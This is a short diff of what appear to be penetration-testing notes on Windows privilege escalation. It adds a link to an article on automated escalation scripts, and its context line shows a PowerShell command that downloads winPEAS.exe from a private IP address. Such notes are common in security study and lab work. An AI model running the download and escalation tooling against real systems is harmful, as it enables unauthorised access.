@@ -90,3 +90,6 @@ powershell -c wget "http://10.4.3.98/winPEAS.exe" -outfile "winPEAS.exe"
 
 https://www.addictivetips.com/windows-tips/look-up-registry-values-from-command-prompt-on-windows-10/
 
+***
+# Automated Script
+https://www.hackingarticles.in/window-privilege-escalation-automated-script/
